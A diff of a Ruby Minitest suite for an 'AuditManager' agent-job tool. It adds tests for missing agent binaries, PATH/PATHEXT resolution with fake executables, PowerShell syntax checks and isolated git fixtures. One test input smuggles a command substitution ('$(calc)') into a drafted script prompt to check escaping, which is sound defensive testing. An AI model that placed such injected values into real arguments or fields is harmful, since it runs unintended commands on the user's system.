-      AuditManager::Runner.new(config: @config).run_job("ctx-job")
+      runner.stub(:execute_with_timeout, capture) { runner.run_job("ctx-job") }
       prompt = File.read(dump)
       assert_includes prompt, "truncated at 20 bytes"
       refute_includes prompt, "SECRET_CONTEXT_MARKER"
     ensure
-      ENV.delete("KLIM_INLINE_REPORT_MAX_BYTES")
+      saved_cap.nil? ? ENV.delete("KLIM_INLINE_REPORT_MAX_BYTES") : ENV["KLIM_INLINE_REPORT_MAX_BYTES"] = saved_cap
     end
   end
 
@@ -8247,6 +8524,27 @@ class AuditManagerTest < Minitest::Test
     assert_includes report, "interpreter 'pwsh' was not found in PATH"
     assert_includes report, "To fix"
     refute_includes report, "Runner error: Errno::ENOENT"
+  end
+
+  def test_runner_prompt_job_reports_missing_custom_agent_binary
+    store = AuditManager::JobStore.new(@config)
+    store.save({ "id" => "missing-agent-job", "name" => "Missing Agent", "enabled" => true,
+                 "repo_dir" => @repo_dir, "agent_type" => "custom", "agent_bin" => "klim-nonexistent-agent",
+                 "source_type" => "prompt", "audit_prompt" => "Inspect the repo", "timeout_sec" => 60 },
+               creating: true)
+
+    rec = AuditManager::AgentRegistry.stub(:resolve_binary, nil) do
+      AuditManager::Runner.new(config: @config).run_job("missing-agent-job")
+    end
+
+    assert_equal "error", rec["status"], rec.inspect
+    assert_equal 127, rec["exit_code"]
+    assert_path_exists rec["report_file"]
+    report = File.read(rec["report_file"])
+    assert_includes report, "Cannot run job because agent binary 'klim-nonexistent-agent' (custom) was not found in PATH."
+    assert(AuditManager::HistoryStore.new(@config).all.any? do |entry|
+      entry["job_id"] == "missing-agent-job" && entry["status"] == "error" && entry["exit_code"] == 127
+    end)
   end
 
   def test_worktree_manager_cleanup_surfaces_permission_and_out_of_path_failures
@@ -9579,11 +9877,20 @@ class AuditManagerTest < Minitest::Test
     [code, out.string, err.string]
   end
 
+  # True when `name` can be spawned from PATH on this host. On Windows,
+  # Open3 resolves PATHEXT extensions (e.g. node -> node.exe), so include them
+  # here to avoid skipping tests that would actually run.
+  def host_tool_available?(name)
+    exts = AuditManager::Platform.windows? ? (ENV.fetch("PATHEXT", ".EXE;.CMD;.BAT;.COM").split(";") + [""]) : [""]
+    ENV.fetch("PATH", "").split(File::PATH_SEPARATOR).any? do |dir|
+      exts.any? { |ext| File.executable?(File.join(dir, "#{name}#{ext}")) }
+    end
+  end
+
   # Runs the real browser t() from public/app.js under node with a stubbed
   # <html> carrying the given locale and data-i18n bridge, and returns t(key).
   def run_app_js_t(locale, bridge, key)
-    path_dirs = ENV.fetch("PATH", "").split(File::PATH_SEPARATOR)
-    skip "node is required to test the JavaScript i18n bridge" unless path_dirs.any? { |dir| File.executable?(File.join(dir, "node")) }
+    skip "node is required to test the JavaScript i18n bridge" unless host_tool_available?("node")
 
     app_js = File.read(File.expand_path("../public/app.js", __dir__))
     tail = app_js.rindex("})();")
@@ -10021,6 +10328,87 @@ class AuditManagerTest < Minitest::Test
         assert_equal true, result["ok"]
         assert_equal ".sh", seen_ext
       end
+    end
+  end
+
+  def test_drafting_pipeline_request_json_resolves_fake_executable_from_path_and_pathext
+    fake_bin = File.join(@tmp_dir, "draft-fake-bin")
+    FileUtils.mkdir_p(fake_bin)
+    # No shebang / invalid command: resolution succeeds via PATH (and PATHEXT
+    # on Windows), then spawning the fake executable fails cleanly.
+    fake_name = "klim-fake-drafter"
+    fake_path = if AuditManager::Platform.windows?
+                  File.join(fake_bin, "#{fake_name}.CMD")
+                else
+                  File.join(fake_bin, fake_name)
+                end
+    File.write(fake_path, AuditManager::Platform.windows? ? "@echo off\r\nnot-a-real-command\r\n" : "not an executable format\n")
+    File.chmod(0o755, fake_path) unless AuditManager::Platform.windows?
+
+    prev_path = ENV["PATH"]
+    prev_agent_bin = ENV["AUDIT_DEFAULT_AGENT_BIN"]
+    begin
+      ENV["PATH"] = "#{fake_bin}#{File::PATH_SEPARATOR}#{prev_path}"
+      ENV["AUDIT_DEFAULT_AGENT_BIN"] = fake_name
+
+      drafter = AuditManager::AgentDrafter.new(config: @config)
+      _out, _warn = capture_io do
+        assert_equal fake_name, @config.default_agent_bin_for("agy")
+        assert_equal File.expand_path(fake_path), AuditManager::AgentRegistry.resolve_binary(fake_name)
+        result = drafter.request_json(prompt: "draft", agent_type: "agy")
+        refute result[:ok]
+        assert_includes result[:error], "Agent 'agy'"
+        refute_kind_of Exception, result
+      end
+    ensure
+      prev_path.nil? ? ENV.delete("PATH") : ENV["PATH"] = prev_path
+      prev_agent_bin.nil? ? ENV.delete("AUDIT_DEFAULT_AGENT_BIN") : ENV["AUDIT_DEFAULT_AGENT_BIN"] = prev_agent_bin
+    end
+  end
+
+  def test_drafting_pipeline_dry_run_script_uses_real_binary_resolution_and_syntax_check
+    fake_bin = File.join(@tmp_dir, "draft-syntax-bin")
+    FileUtils.mkdir_p(fake_bin)
+    windows = AuditManager::Platform.windows?
+    if windows
+      File.write(File.join(fake_bin, "pwsh.CMD"), "@echo off\r\nexit /b 0\r\n")
+    else
+      fake_bash = File.join(fake_bin, "bash")
+      # Use /bin/sh: an env bash shebang would re-resolve bash through the overridden PATH and recurse.
+      File.write(fake_bash, "#!/bin/sh\nexit 0\n")
+      File.chmod(0o755, fake_bash)
+    end
+
+    prev_path = ENV["PATH"]
+    begin
+      ENV["PATH"] = "#{fake_bin}#{File::PATH_SEPARATOR}#{prev_path}"
+      drafter = AuditManager::ResourceDrafter.new(config: @config)
+      @config.stub(:default_script_ext, windows ? ".ps1" : ".sh") do
+        result = drafter.send(:dry_run_script, "list large files", "agy")
+        assert result["ok"]
+        assert_equal true, result["syntax"][:ok]
+        refute result["syntax"][:skipped]
+        assert_includes result.dig("draft", "content"), windows ? "$ErrorActionPreference" : "#!/usr/bin/env bash"
+      end
+    ensure
+      prev_path.nil? ? ENV.delete("PATH") : ENV["PATH"] = prev_path
+    end
+  end
+
+  def test_generated_powershell_templates_and_drafts_parse_with_pwsh
+    shell = AuditManager::AgentRegistry.resolve_binary("pwsh") || AuditManager::AgentRegistry.resolve_binary("powershell")
+    skip "pwsh is required to parse generated PowerShell templates" unless shell
+
+    store = AuditManager::ScriptStore.new(@config)
+    store.templates(windows: true).each_value do |content|
+      assert_powershell_syntax(content, shell: shell)
+    end
+    assert_powershell_syntax(@config.default_inline_script(windows: true), shell: shell)
+
+    drafter = AuditManager::ResourceDrafter.new(config: @config)
+    @config.stub(:default_script_ext, ".ps1") do
+      draft = drafter.send(:dry_run_script, 'audit $(calc) "quote" $env:X `tick`', "agy")
+      assert_powershell_syntax(draft.dig("draft", "content"), shell: shell)
     end
   end
 
@@ -11389,6 +11777,41 @@ class AuditManagerTest < Minitest::Test
 
   private
 
+  # Parses a PowerShell script with the host's pwsh/powershell binary using
+  # -File (which populates $args reliably on Windows, unlike -Command <script>
+  # arg). Skips cleanly on hosts without PowerShell.
+  def assert_powershell_syntax(content, shell: nil)
+    shell ||= AuditManager::AgentRegistry.resolve_binary("pwsh") || AuditManager::AgentRegistry.resolve_binary("powershell")
+    skip "pwsh is required to parse generated PowerShell templates" unless shell
+
+    Dir.mktmpdir("klim-pwsh-syntax-") do |dir|
+      script_path = File.join(dir, "template.ps1")
+      parser_path = File.join(dir, "parse.ps1")
+      File.write(script_path, content)
+      File.write(parser_path, <<~PS1)
+        $errors = $null
+        [void][System.Management.Automation.Language.Parser]::ParseFile($args[0], [ref]$null, [ref]$errors)
+        if ($errors.Count -gt 0) {
+          $errors | ForEach-Object { [Console]::Error.WriteLine($_.Message) }
+          exit 1
+        }
+      PS1
+      _out, err, status = Open3.capture3(shell, "-NoProfile", "-NonInteractive", "-File", parser_path, script_path)
+      assert_predicate status, :success?, "PowerShell parser rejected template: #{err}"
+    end
+  end
+
+  # Switches Rack::Test to an isolated Sinatra subclass so probe routes never
+  # mutate the shared DashboardApp route table.
+  def use_probe_app(&)
+    @probe_app = Class.new(AuditManager::DashboardApp)
+    @probe_app.set :raise_errors, false
+    @probe_app.class_eval(&)
+    @_rack_test_sessions = nil
+    @_rack_test_current_session = nil
+    header "Origin", "http://127.0.0.1"
+  end
+
   # Runs a node harness against real snippets extracted from public/app.js and
   # returns its JSON stdout. Keeps browser-logic regressions testable without
   # adding a JS test framework dependency.
@@ -11442,12 +11865,33 @@ class AuditManagerTest < Minitest::Test
   end
 
   def init_temp_git_repo(dir)
-    Open3.capture3("git", "init", chdir: dir)
-    Open3.capture3("git", "config", "user.email", "test@example.local", chdir: dir)
-    Open3.capture3("git", "config", "user.name", "Test User", chdir: dir)
+    # Host git config (commit.gpgsign, global core.hooksPath, ...) must never
+    # break fixture commits. Isolate system/global config and point hooks at an
+    # empty directory inside .git/ (no /dev/null so this works on Windows).
+    git_env = {
+      "GIT_CONFIG_NOSYSTEM" => "1",
+      "GIT_CONFIG_GLOBAL" => File.join(dir, ".empty-gitconfig"),
+      "GIT_AUTHOR_NAME" => "Test User",
+      "GIT_AUTHOR_EMAIL" => "test@example.local",
+      "GIT_COMMITTER_NAME" => "Test User",
+      "GIT_COMMITTER_EMAIL" => "test@example.local"
+    }
+    git = lambda do |*args|
+      out, err, status = Open3.capture3(git_env, "git", *args, chdir: dir)
+      raise "fixture git #{args.join(" ")} failed in #{dir}: #{err.strip}" unless status.success?
+
+      out
+    end
+
+    hooks_dir = File.join(dir, ".git", "inert-hooks")
+    git.call("init")
+    FileUtils.mkdir_p(hooks_dir)
+    inert_flags = ["-c", "commit.gpgSign=false", "-c", "core.hooksPath=#{File.expand_path(hooks_dir)}"]
+    git.call(*inert_flags, "config", "user.email", "test@example.local")
+    git.call(*inert_flags, "config", "user.name", "Test User")
     File.write(File.join(dir, "README.md"), "# Temp Repo\n")
-    Open3.capture3("git", "add", "README.md", chdir: dir)
-    Open3.capture3("git", "commit", "-m", "Initial commit", chdir: dir)
+    git.call(*inert_flags, "add", "README.md")
+    git.call(*inert_flags, "commit", "-m", "Initial commit")
   end
 
   def write_worktree_manifest(name, job_id:, repo_dir:)
